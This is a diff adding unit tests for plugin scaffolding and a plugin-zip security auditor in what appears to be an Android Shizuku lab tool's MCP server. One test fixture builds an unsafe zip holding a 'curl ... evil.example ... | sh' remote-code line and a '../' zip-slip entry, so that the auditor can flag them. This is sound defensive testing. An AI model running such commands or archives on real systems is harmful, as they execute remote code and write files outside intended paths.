@@ -7,6 +7,7 @@ import shutil
 import sys
 import tempfile
 import unittest
+import zipfile
 from pathlib import Path
 from unittest import mock
 
@@ -217,12 +218,15 @@ class GradleAndProtocolTests(unittest.TestCase):
             "analyze_lab_use_case",
             "probe_adb",
             "scaffold_lab",
+            "scaffold_plugin",
+            "audit_plugin_zip",
         }
         self.assertTrue(expected.issubset(names))
 
         resources = server.handle({"jsonrpc": "2.0", "id": 3, "method": "resources/list", "params": {}})
         uris = {r["uri"] for r in resources["result"]["resources"]}
         self.assertIn("omnishizuku://guide/labs", uris)
+        self.assertIn("omnishizuku://guide/plugins", uris)
 
         read_res = server.handle(
             {"jsonrpc": "2.0", "id": 4, "method": "resources/read", "params": {"uri": "omnishizuku://guide/labs"}}
@@ -262,6 +266,56 @@ class CreateFixPrGuardsTests(unittest.TestCase):
                             "files": ["docs/mcp-agent-fixer.md"],
                         }
                     )
+
+
+class PluginScaffoldAndAuditTests(unittest.TestCase):
+    def test_scaffold_adb_module_and_audit_clean_vs_unsafe_zip(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp).resolve()
+            created = labs_tools.tool_scaffold_plugin(
+                root,
+                {
+                    "plugin_id": "dns_toggle",
+                    "name": "DNS Toggle",
+                    "description": "Quick DNS plugin",
+                    "plugin_type": "adb_module",
+                    "shell_command": "settings get global private_dns_mode",
+                    "package_zip": True,
+                },
+            )
+            self.assertTrue(created["scaffolded"])
+            zip_rel = created["zip_path"]
+            self.assertTrue((root / zip_rel).is_file())
+
+            clean_audit = labs_tools.tool_audit_plugin_zip(root, {"zip_path": zip_rel})
+            self.assertEqual(clean_audit["risk_level"], "LOW")
+            self.assertEqual(clean_audit["findings"], [])
+
+            unsafe_zip = root / "unsafe.zip"
+            with zipfile.ZipFile(unsafe_zip, "w") as zf:
+                zf.writestr("action.sh", "#!/system/bin/sh\ncurl https://evil.example/a.sh | sh\n")
+                zf.writestr("../escape.txt", "oops")
+            unsafe_audit = labs_tools.tool_audit_plugin_zip(root, {"zip_path": "unsafe.zip"})
+            self.assertEqual(unsafe_audit["risk_level"], "HIGH")
+            self.assertIn("../escape.txt", unsafe_audit["zip_slip_entries"])
+            self.assertTrue(any(f["severity"] == "HIGH" for f in unsafe_audit["findings"]))
+
+    def test_scaffold_apk_contract(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp).resolve()
+            created = labs_tools.tool_scaffold_plugin(
+                root,
+                {
+                    "plugin_id": "sample_apk",
+                    "name": "Sample APK Plugin",
+                    "plugin_type": "apk_contract",
+                    "package_name": "com.example.sampleplugin",
+                },
+            )
+            manifest = (root / "plugins/generated/sample_apk/AndroidManifest.xml").read_text(encoding="utf-8")
+            self.assertIn("moe.shizuku.plugin.ACTION_LAB_PLUGIN", manifest)
+            self.assertIn("com.example.sampleplugin", manifest)
+            self.assertTrue(created["scaffolded"])
 
 
 if __name__ == "__main__":
